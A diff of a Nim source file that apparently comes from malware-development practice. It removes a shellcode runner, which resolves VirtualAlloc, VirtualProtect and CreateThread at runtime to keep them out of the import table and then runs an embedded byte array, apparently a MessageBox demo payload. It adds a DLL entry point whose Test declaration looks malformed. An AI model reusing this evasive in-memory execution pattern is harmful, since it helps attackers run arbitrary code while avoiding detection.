@@ -33,83 +33,14 @@ var shellcode: array[322, byte] = [
 0x65,0x42,0x6f,0x78,0x00,0x75,0x73,0x65,0x72,0x33,0x32,0x2e,
 0x64,0x6c,0x6c,0x00]
 
+proc NimMain() {.cdecl, importc.}
 
-proc iat_VirtualAlloc(kernel32:HMODULE,len:SIZE_T): LPVOID=
-  let address_VirtualAlloc = GetProcAddress(kernel32,"VirtualAlloc")
-  # pointeur de fonction
-  type VirtualAllocFunc = proc(
-    address: LPVOID,
-    size: SIZE_T,
-    allocType:DWORD,
-    protect: DWORD
-    ): LPVOID {.stdcall.}
-
-  let pointer_VirtualAlloc = cast[VirtualAllocFunc](address_VirtualAlloc)
-
-  let buffer = pointer_VirtualAlloc(nil,len, MEM_COMMIT,PAGE_READWRITE)
-
-  return buffer
+proc Test(){.stdcall, exportc, dynlib.}
+    MessageBox(0, "DLL Loaded!", "Nim is Powerful", MB_OK)
 
 
-proc iat_VirtualProtect(kernel32: HMODULE,mem_allocated: LPVOID,size:SIZE_T,new_protect: DWORD,old_protect: PDWORD ):bool=
-  
-  let address_virtualProtect = GetProcAddress(kernel32,"VirtualProtect")
-
-  type VirtualProtectFunc = proc(
-    address:LPVOID,
-    size : SIZE_T,
-    allocType:DWORD,
-    old_protect:PDWORD): WINBOOL {.stdcall.}
-
-  let pointer_VirtualProtect = cast[VirtualProtectFunc](address_virtualProtect)
-
-  let ret_val= pointer_VirtualProtect(mem_allocated,size,PAGE_EXECUTE_READ, old_protect)
-  return ret_val
-
-proc iat_CreateThread(kernel32:HMODULE,threadId:LPDWORD,mem_allocated:LPTHREAD_START_ROUTINE) : HANDLE = 
-  let address_CreateThread = GetProcAddress(kernel32,"CreateThread")
-
-  type CreateThreadFunc = proc(
-    security_attribute: LPSECURITY_ATTRIBUTES,
-    size: SIZE_T,
-    start_address: LPTHREAD_START_ROUTINE,
-    parameter: LPVOID,
-    flags: DWORD,
-    lpThreadId: LPDWORD
-  ): HANDLE {.stdcall.}
-  let pointer_createThread = cast[CreateThreadFunc](address_CreateThread)
-
-  let handle = pointer_createThread(
-  nil,
-  0,
-  mem_allocated,
-  nil,
-  0,
-  threadId
-  )
-
-  return handle
-
-
-proc Main() =
-  let kernel32 = LoadLibraryA("kernel32.dll")
-
-  let allocated = iat_VirtualAlloc(kernel32, shellcode.len)
-
-  copyMem(allocated, unsafeAddr shellcode[0], shellcode.len)
-
-  var oldProtect: DWORD
-  discard iat_VirtualProtect(kernel32,allocated, cast[SIZE_T](shellcode.len), PAGE_EXECUTE_READ, addr oldProtect)
-
-  var threadId: DWORD
-  let thread = iat_CreateThread(kernel32,addr threadId,cast[LPTHREAD_START_ROUTINE](allocated))
-
-  if thread == 0:
-    echo "Thread creation failed"
-    quit(1)
-
-  discard WaitForSingleObject(thread, INFINITE)
-  discard CloseHandle(thread)
-
-when isMainModule:
-  Main()
+proc DllMain(hinstDLL: HINSTANCE, fdwReason: DWORD, lpvReserved: LPVOID): BOOL {.stdcall, exportc, dynlib.} =
+  if fdwReason == DLL_PROCESS_ATTACH:
+    NimMain()
+    Test()
+  return true
